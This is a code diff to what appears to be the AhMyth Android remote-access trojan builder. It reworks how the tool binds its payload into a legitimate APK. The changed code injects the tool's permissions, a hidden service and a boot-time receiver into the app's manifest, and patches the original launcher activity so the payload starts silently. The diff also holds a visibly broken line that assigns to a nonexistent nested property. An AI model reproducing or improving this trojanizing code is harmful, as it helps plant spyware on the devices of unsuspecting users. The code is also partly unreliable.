@@ -8,6 +8,7 @@ var victimsList = remote.require('./main');
 const CONSTANTS = require(__dirname + '/assets/js/Constants')
 var homeDir = require('homedir');
 var path = require("path");
+var xml2js = require('xml2js');
 
 //--------------------------------------------------------------
 var viclist = {};
@@ -99,6 +100,8 @@ app.controller("AppCtrl", ($scope) => {
 
 
 
+
+
     // function to open the dialog and choose apk to be bindded
     $appCtrl.BrowseApk = () => {
         dialog.showOpenDialog(function(fileNames) {
@@ -155,6 +158,9 @@ app.controller("AppCtrl", ($scope) => {
     }
 
 
+
+
+
     // function to copy ahmyth source files to the orginal app
     // and if success go to generate the apk
     $appCtrl.CopyAhmythFilesAndGenerateApk = (apkFolder) => {
@@ -172,30 +178,125 @@ app.controller("AppCtrl", ($scope) => {
     };
 
 
-    // fuction to copy all the ahmyth permissions to the orginal app
-    $appCtrl.copyPermissions = (manifest) => {
-        var firstPart = manifest.substring(0, manifest.indexOf("<application"));
-        var lastPart = manifest.substring(manifest.indexOf("<application"));
+    // function to modify the manifest with permissions and components
+    // uses xml2js for robust XML parsing
+    $appCtrl.modifyManifest = (manifest, bindingMethod) => {
+        return new Promise((resolve, reject) => {
+            var parser = new xml2js.Parser({ explicitArray: false });
+            parser.parseString(manifest, (err, result) => {
+                if (err) {
+                    $appCtrl.Log('Manifest parsing failed: ' + err, CONSTANTS.logStatus.FAIL);
+                    reject(err);
+                    return;
+                }
 
-        var permArray = CONSTANTS.permissions;
-        for (var i = 0; i < permArray.length; i++) {
-            var permissionName = permArray[i].substring(permArray[i].indexOf('name="') + 6);
-            permissionName = permissionName.substring(0, permissionName.indexOf('"'));
-            if (firstPart.indexOf(permissionName) == -1) {
-                firstPart = firstPart + "\n" + permArray[i];
-            }
-        }
+                try {
+                    // Ensure manifest structure
+                    if (!result.manifest) {
+                        throw new Error('Invalid manifest: missing root element');
+                    }
 
-        return (firstPart + lastPart);
+                    var manifestObj = result.manifest;
 
+                    // Build sets of existing permissions and features to avoid duplicates
+                    var existingPerms = new Set();
+                    var existingFeatures = new Set();
+
+                    if (manifestObj['uses-permission']) {
+                        var perms = Array.isArray(manifestObj['uses-permission']) ? manifestObj['uses-permission'] : [manifestObj['uses-permission']];
+                        perms.forEach(p => {
+                            if (p.$ && p.$['android:name']) {
+                                existingPerms.add(p.$['android:name']);
+                            }
+                        });
+                    }
+
+                    if (manifestObj['uses-feature']) {
+                        var features = Array.isArray(manifestObj['uses-feature']) ? manifestObj['uses-feature'] : [manifestObj['uses-feature']];
+                        features.forEach(f => {
+                            if (f.$ && f.$['android:name']) {
+                                existingFeatures.add(f.$['android:name']);
+                            }
+                        });
+                    }
+
+                    // Inject missing permissions
+                    CONSTANTS.permissions.forEach(permString => {
+                        // Parse permission string to extract name
+                        var match = permString.match(/android:name="([^"]+)"/);
+                        if (match) {
+                            var permName = match[1];
+                            if (permString.startsWith('<uses-permission') && !existingPerms.has(permName)) {
+                                if (!manifestObj['uses-permission']) manifestObj['uses-permission'] = [];
+                                else if (!Array.isArray(manifestObj['uses-permission'])) manifestObj['uses-permission'] = [manifestObj['uses-permission']];
+                                manifestObj['uses-permission'].push({ '$': { 'android:name': permName } });
+                                existingPerms.add(permName);
+                            } else if (permString.startsWith('<uses-feature') && !existingFeatures.has(permName)) {
+                                if (!manifestObj['uses-feature']) manifestObj['uses-feature'] = [];
+                                else if (!Array.isArray(manifestObj['uses-feature'])) manifestObj['uses-feature'] = [manifestObj['uses-feature']];
+                                manifestObj['uses-feature'].push({ '$': { 'android:name': permName } });
+                                existingFeatures.add(permName);
+                            }
+                        }
+                    });
+
+                    // Inject service and receiver based on binding method
+                    if (!manifestObj.application) {
+                        manifestObj.application = { '$': {} };
+                    }
+                    if (!manifestObj.application.service) manifestObj.application.service = [];
+                    else if (!Array.isArray(manifestObj.application.service)) manifestObj.application.application.service = [manifestObj.application.service];
+
+                    if (!manifestObj.application.receiver) manifestObj.application.receiver = [];
+                    else if (!Array.isArray(manifestObj.application.receiver)) manifestObj.application.receiver = [manifestObj.application.receiver];
+
+                    // Add MainService
+                    var hasMainService = manifestObj.application.service.some(s => s.$ && s.$['android:name'] === 'ahmyth.mine.king.ahmyth.MainService');
+                    if (!hasMainService) {
+                        manifestObj.application.service.push({
+                            '$': {
+                                'android:name': 'ahmyth.mine.king.ahmyth.MainService',
+                                'android:enabled': 'true',
+                                'android:exported': 'false'
+                            }
+                        });
+                    }
+
+                    if (bindingMethod === 'BOOT') {
+                        // Add MyReceiver for BOOT_COMPLETED
+                        var hasMyReceiver = manifestObj.application.receiver.some(r => r.$ && r.$['android:name'] === 'ahmyth.mine.king.ahmyth.MyReceiver');
+                        if (!hasMyReceiver) {
+                            manifestObj.application.receiver.push({
+                                '$': {
+                                    'android:name': 'ahmyth.mine.king.ahmyth.MyReceiver',
+                                    'android:enabled': 'true',
+                                    'android:exported': 'true'
+                                },
+                                'intent-filter': {
+                                    'action': { '$': { 'android:name': 'android.intent.action.BOOT_COMPLETED' } }
+                                }
+                            });
+                        }
+                    }
+
+                    // Rebuild XML
+                    var builder = new xml2js.Builder({ headless: true, renderOpts: { pretty: true, indent: '    ', newline: '\n' } });
+                    var xml = builder.buildObject({ manifest: manifestObj });
+                    resolve(xml);
+                } catch (e) {
+                    $appCtrl.Log('Manifest modification failed: ' + e, CONSTANTS.logStatus.FAIL);
+                    reject(e);
+                }
+            });
+        });
     };
 
 
-    // function to use onBoot method 
-    // it will bind ahmyth to orginal app 
+    // function to use onBoot method
+    // it will bind ahmyth to orginal app
     // and ahmyth will start once the device rebooted
     // if success then go to copy all the rest ahmyth files to orginal app
-    // this method is working almost on every app 
+    // this method is working almost on every app
     $appCtrl.BindOnBoot = (apkFolder) => {
         fs.readFile(path.join(apkFolder, "AndroidManifest.xml"), 'utf8', (error, data) => {
             if (error) {
@@ -203,28 +304,28 @@ app.controller("AppCtrl", ($scope) => {
                 return;
             }
 
-            var ahmythService = CONSTANTS.ahmythService;
-            var ahmythReciver = CONSTANTS.ahmythReciver;
             $appCtrl.Log('Modifying AndroidManifest.xml...');
-            var permManifest = $appCtrl.copyPermissions(data);
-            var newManifest = permManifest.substring(0, permManifest.indexOf("</application>")) + ahmythService + ahmythReciver + permManifest.substring(permManifest.indexOf("</application>"));
-            fs.writeFile(path.join(apkFolder, "AndroidManifest.xml"), newManifest, 'utf8', (error) => {
-                if (error) {
-                    $appCtrl.Log('Modifying AndroidManifest.xml Failed', CONSTANTS.logStatus.FAIL);
-                    return;
-                }
-                $appCtrl.CopyAhmythFilesAndGenerateApk(apkFolder);
-
-            });
-
+            $appCtrl.modifyManifest(data, 'BOOT')
+                .then(newManifest => {
+                    fs.writeFile(path.join(apkFolder, "AndroidManifest.xml"), newManifest, 'utf8', (error) => {
+                        if (error) {
+                            $appCtrl.Log('Writing AndroidManifest.xml Failed', CONSTANTS.logStatus.FAIL);
+                            return;
+                        }
+                        $appCtrl.CopyAhmythFilesAndGenerateApk(apkFolder);
+                    });
+                })
+                .catch(err => {
+                    $appCtrl.Log('Manifest modification failed: ' + err, CONSTANTS.logStatus.FAIL);
+                });
         });
-
     };
 
 
 
-    // function to use OnLauncher method 
-    // it will bind ahmyth to orginal app 
+
+    // function to use OnLauncher method
+    // it will bind ahmyth to orginal app
     // and ahmyth will start once the orginal app started
     // if success then go to copy all the rest ahmyth files to orginal app
     // this method is not working on every app (unstable)
@@ -237,52 +338,56 @@ app.controller("AppCtrl", ($scope) => {
                 return;
             }
 
-            var lanucherPath = GetLanucherPath(data, path.join(apkFolder, "smali/"));
-            if (lanucherPath == -1) {
-                $appCtrl.Log("Cannot find the lanucher activity , try the other binding method.", CONSTANTS.logStatus.FAIL);
-                return;
-            }
-
-            var ahmythService = CONSTANTS.ahmythService;
-            $appCtrl.Log('Modifying AndroidManifest.xml...');
-            var permManifest = $appCtrl.copyPermissions(data);
-            var newManifest = permManifest.substring(0, permManifest.indexOf("</application>")) + ahmythService + permManifest.substring(permManifest.indexOf("</application>"));
-            fs.writeFile(path.join(apkFolder, "AndroidManifest.xml"), newManifest, 'utf8', (error) => {
-                if (error) {
-                    $appCtrl.Log('Modifying AndroidManifest.xml Failed', CONSTANTS.logStatus.FAIL);
-                    return;
-                }
-
-                $appCtrl.Log("Fetching lanucher activity...");
-                fs.readFile(lanucherPath, 'utf8', (error, data) => {
-                    if (error) {
-                        $appCtrl.Log('Reading launcher activity Failed ', CONSTANTS.logStatus.FAIL);
+            GetLauncherActivity(data, path.join(apkFolder, "smali/"))
+                .then(launcherPath => {
+                    if (launcherPath == -1) {
+                        $appCtrl.Log("Cannot find the launcher activity , try the other binding method.", CONSTANTS.logStatus.FAIL);
                         return;
                     }
 
-
-                    var startService = CONSTANTS.serviceSrc + lanucherPath.substring(lanucherPath.indexOf("smali/") + 6, lanucherPath.indexOf(".smali")) + CONSTANTS.serviceStart;
-
-
-                    var key = CONSTANTS.orgAppKey;
-                    $appCtrl.Log("Modifiying lanucher activity...");
-                    var output = data.substring(0, data.indexOf(key) + key.length) + startService + data.substring(data.indexOf(key) + key.length);
-                    fs.writeFile(lanucherPath, output, 'utf8', (error) => {
+                    $appCtrl.Log('Modifying AndroidManifest.xml...');
+                    return $appCtrl.modifyManifest(data, 'ACTIVITY')
+                        .then(newManifest => {
+                            return { manifest: newManifest, launcherPath: launcherPath };
+                        });
+                })
+                .then(result => {
+                    fs.writeFile(path.join(apkFolder, "AndroidManifest.xml"), result.manifest, 'utf8', (error) => {
                         if (error) {
-                            $appCtrl.Log('Modifying lanucher activity Failed', logStatus.FAIL);
+                            $appCtrl.Log('Writing AndroidManifest.xml Failed', CONSTANTS.logStatus.FAIL);
                             return;
                         }
 
-                        $appCtrl.CopyAhmythFilesAndGenerateApk(apkFolder);
+                        $appCtrl.Log("Fetching launcher activity...");
+                        fs.readFile(result.launcherPath, 'utf8', (error, data) => {
+                            if (error) {
+                                $appCtrl.Log('Reading launcher activity Failed ', CONSTANTS.logStatus.FAIL);
+                                return;
+                            }
 
+                            // Convert smali class path to internal name for Intent
+                            var className = result.launcherPath.substring(result.launcherPath.indexOf("smali/") + 6, result.launcherPath.indexOf(".smali")).replace(/\//g, '/');
+                            var startService = CONSTANTS.serviceSrc + className + CONSTANTS.serviceStart;
+
+                            var key = CONSTANTS.orgAppKey;
+                            $appCtrl.Log("Modifiying launcher activity...");
+                            var output = data.substring(0, data.indexOf(key) + key.length) + startService + data.substring(data.indexOf(key) + key.length);
+                            fs.writeFile(result.launcherPath, output, 'utf8', (error) => {
+                                if (error) {
+                                    $appCtrl.Log('Modifying launcher activity Failed', CONSTANTS.logStatus.FAIL);
+                                    return;
+                                }
+
+                                $appCtrl.CopyAhmythFilesAndGenerateApk(apkFolder);
+
+                            });
+                        });
                     });
-
-
+                })
+                .catch(err => {
+                    $appCtrl.Log('BindOnLauncher failed: ' + err, CONSTANTS.logStatus.FAIL);
                 });
-            });
-
         });
-
     }
 
     // fired when user click build buttom
@@ -348,7 +453,6 @@ app.controller("AppCtrl", ($scope) => {
                             else if ($appCtrl.bindApk.method == 'ACTIVITY')
                                 $appCtrl.BindOnLauncher(apkFolder);
 
-
                         });
                 }
             });
@@ -359,63 +463,115 @@ app.controller("AppCtrl", ($scope) => {
 
 
 
-
-
-
-
-
 });
 
 
 
-//function to extract the luncher activity from the orginal app
-function GetLanucherPath(manifest, smaliPath) {
 
-
-    var regex = /<activity/gi,
-        result, indices = [];
-    while ((result = regex.exec(manifest))) {
-        indices.push(result.index);
-    }
-
-    var indexOfLauncher = manifest.indexOf("android.intent.category.LAUNCHER");
-    var indexOfActivity = -1;
-
-    if (indexOfLauncher != -1) {
-        manifest = manifest.substring(0, indexOfLauncher);
-        for (var i = indices.length - 1; i >= 0; i--) {
-            if (indices[i] < indexOfLauncher) {
-                indexOfActivity = indices[i];
-                manifest = manifest.substring(indexOfActivity, manifest.length);
-                break;
+//function to extract the launcher activity from the orginal app
+//Rewritten using xml2js for robust manifest parsing (fixes Issue #315)
+function GetLauncherActivity(manifest, smaliPath) {
+    return new Promise((resolve, reject) => {
+        var parser = new xml2js.Parser({ explicitArray: false });
+        parser.parseString(manifest, (err, result) => {
+            if (err) {
+                reject(err);
+                return;
             }
-        }
 
-
-        if (indexOfActivity != -1) {
-
-            if (manifest.indexOf('android:targetActivity="') != -1) {
-                manifest = manifest.substring(manifest.indexOf('android:targetActivity="') + 24);
-                manifest = manifest.substring(1, manifest.indexOf('"'))
-                manifest += '.smali';
-                var files = fs.walkSync(smaliPath);
-                for (var i = 0; i < files.length; i++) {
-                    if (files[i].substring(files[i].lastIndexOf("/") + 1) == manifest)
-                        return files[i];
+            try {
+                if (!result.manifest || !result.manifest.application) {
+                    resolve(-1);
+                    return;
                 }
 
-            } else {
-                manifest = manifest.substring(manifest.indexOf('android:name="') + 14);
-                manifest = manifest.substring(0, manifest.indexOf('"'))
-                manifest = manifest.replace(/\./g, "/");
-                manifest = path.join(smaliPath, manifest) + ".smali"
-                return manifest;
+                var app = result.manifest.application;
+                var launcherActivityName = null;
+
+                // 1. Check for activity-alias with LAUNCHER category (highest priority)
+                if (app['activity-alias']) {
+                    var aliases = Array.isArray(app['activity-alias']) ? app['activity-alias'] : [app['activity-alias']];
+                    for (var alias of aliases) {
+                        if (alias['intent-filter']) {
+                            var filters = Array.isArray(alias['intent-filter']) ? alias['intent-filter'] : [alias['intent-filter']];
+                            for (var filter of filters) {
+                                var actions = filter.action ? (Array.isArray(filter.action) ? filter.action : [filter.action]) : [];
+                                var categories = filter.category ? (Array.isArray(filter.category) ? filter.category : [filter.category]) : [];
+                                var hasMain = actions.some(a => a.$ && a.$['android:name'] === 'android.intent.action.MAIN');
+                                var hasLauncher = categories.some(c => c.$ && c.$['android:name'] === 'android.intent.category.LAUNCHER');
+                                if (hasMain && hasLauncher && alias.$ && alias.$['android:targetActivity']) {
+                                    launcherActivityName = alias.$['android:targetActivity'];
+                                    break;
+                                }
+                            }
+                        }
+                        if (launcherActivityName) break;
+                    }
+                }
+
+                // 2. Fallback: Check for activity with LAUNCHER category
+                if (!launcherActivityName && app.activity) {
+                    var activities = Array.isArray(app.activity) ? app.activity : [app.activity];
+                    for (var activity of activities) {
+                        if (activity['intent-filter']) {
+                            var filters = Array.isArray(activity['intent-filter']) ? activity['intent-filter'] : [activity['intent-filter']];
+                            for (var filter of filters) {
+                                var actions = filter.action ? (Array.isArray(filter.action) ? filter.action : [filter.action]) : [];
+                                var categories = filter.category ? (Array.isArray(filter.category) ? filter.category : [filter.category]) : [];
+                                var hasMain = actions.some(a => a.$ && a.$['android:name'] === 'android.intent.action.MAIN');
+                                var hasLauncher = categories.some(c => c.$ && c.$['android:name'] === 'android.intent.category.LAUNCHER');
+                                if (hasMain && hasLauncher && activity.$ && activity.$['android:name']) {
+                                    launcherActivityName = activity.$['android:name'];
+                                    break;
+                                }
+                            }
+                        }
+                        if (launcherActivityName) break;
+                    }
+                }
+
+                // 3. Fallback: Check for application class name (if no launcher activity found)
+                if (!launcherActivityName && app.$ && app.$['android:name']) {
+                    launcherActivityName = app.$['android:name'];
+                }
+
+                if (!launcherActivityName) {
+                    resolve(-1);
+                    return;
+                }
+
+                // Convert class name to smali file path
+                var smaliFileName = launcherActivityName.replace(/\./g, '/') + '.smali';
+                var fullPath = path.join(smaliPath, smaliFileName);
+
+                // Check if file exists
+                fs.pathExists(fullPath, (err, exists) => {
+                    if (exists) {
+                        resolve(fullPath);
+                    } else {
+                        // Try to find it recursively
+                        findSmaliFile(smaliPath, smaliFileName)
+                            .then(found => resolve(found))
+                            .catch(() => resolve(-1));
+                    }
+                });
+
+            } catch (e) {
+                reject(e);
             }
+        });
+    });
+}
 
-        }
-    }
-    return -1;
-
-
-
+function findSmaliFile(dir, fileName) {
+    return new Promise((resolve, reject) => {
+        fs.walk(dir)
+            .on('data', (item) => {
+                if (item.path.endsWith(fileName)) {
+                    resolve(item.path);
+                }
+            })
+            .on('end', () => reject(new Error('File not found')))
+            .on('error', reject);
+    });
 }
